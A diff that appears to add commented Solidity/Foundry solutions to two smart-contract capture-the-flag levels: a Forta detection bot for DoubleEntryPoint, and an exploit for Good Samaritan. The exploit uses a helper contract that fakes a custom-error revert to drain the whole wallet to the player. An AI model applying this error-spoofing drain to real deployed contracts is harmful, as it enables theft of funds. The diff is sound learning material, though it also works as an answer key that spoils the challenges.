@@ -951,9 +951,98 @@ function run() external {
 
 /*
 Exploit logic:
-
+1. Deploy a custom DetectionBot contract that implements the handleTransaction() function expected by Forta.
+2. Retrieve the CryptoVault and Forta addresses from the deployed DoubleEntryPoint instance.
+3. Register the detection bot using Forta.setDetectionBot().
+4. When DoubleEntryPoint.delegateTransfer() calls Forta.notify(), the detection bot receives the encoded transaction calldata.
+5. Decode the calldata to extract the sender argument. If the sender matches the CryptoVault address, call Forta.raiseAlert(user).
+6. Raising an alert increments botRaisedAlerts, causing the final alert check in delegateTransfer() to fail and revert the transfer.
 
 Platform exploit snippet:
 
+contract DetectionBot { 
 
+    address private cryptoVault;
+    Forta private forta;
+
+    constructor(address vault, address forta_) {
+        cryptoVault = vault;
+        forta = Forta(forta_);
+    }
+
+    function handleTransaction(address user, bytes calldata msgData) external {
+        (, , address sender) = abi.decode(msgData[4:], (address, uint256, address));
+        if (sender == cryptoVault) {
+            forta.raiseAlert(user);
+        }
+    }
+}
+function run() external { 
+    vm.startBroadcast(PLAYER_PRIVATE_KEY); 
+
+    DetectionBot bot = new DetectionBot(
+        doubleEntryPointInstance.cryptoVault(),
+        address(doubleEntryPointInstance.forta())
+    );
+
+    doubleEntryPointInstance.forta().setDetectionBot(address(bot));
+    
+    vm.stopBroadcast(); 
+}
+*/
+
+// ==================================================
+// 28. GOOD SAMARITAN
+// ==================================================
+
+/*
+Exploit logic:
+1. Deploy a HelperContract that stores the GoodSamaritan instance, Coin contract address and player's address.
+2. Call requestDonation() from the helper contract so that the helper becomes the donation recipient.
+3. Implement the notify() callback in the helper contract, which gets called when the Coin contract transfers tokens to a contract address.
+4. When the helper receives the normal 10-coin donation, deliberately revert with a custom NotEnoughBalance() error.
+5. Since the custom error has the same selector as Wallet.NotEnoughBalance(), GoodSamaritan incorrectly interprets it as the wallet's insufficient-balance error.
+6. The catch block calls Wallet.transferRemainder(), transferring the entire remaining wallet balance to the helper.
+7. Transfer all coins held by the helper to PLAYER_ADDRESS.
+
+Platform exploit snippet:
+
+contract HelperContract { 
+
+    GoodSamaritan public goodSamaritan;
+    Coin public coin;
+    address public player;
+
+    error NotEnoughBalance();
+
+    constructor(address instance, address player_) {
+        goodSamaritan = GoodSamaritan(instance);
+        coin = goodSamaritan.coin();
+        player = player_;
+    }
+
+    function attack() external {
+        goodSamaritan.requestDonation();
+
+        uint256 balance = coin.balances(address(this));
+        coin.transfer(player, balance);
+    }
+
+    function notify(uint256 amount) external {
+        if (amount <= 10) {
+            revert NotEnoughBalance();
+        }
+    }
+}
+function run() external { 
+    vm.startBroadcast(PLAYER_PRIVATE_KEY); 
+
+    HelperContract helper = new HelperContract(
+        address(goodSamaritanInstance),
+        PLAYER_ADDRESS
+    );
+
+    helper.attack();
+    vm.stopBroadcast(); 
+}
 */
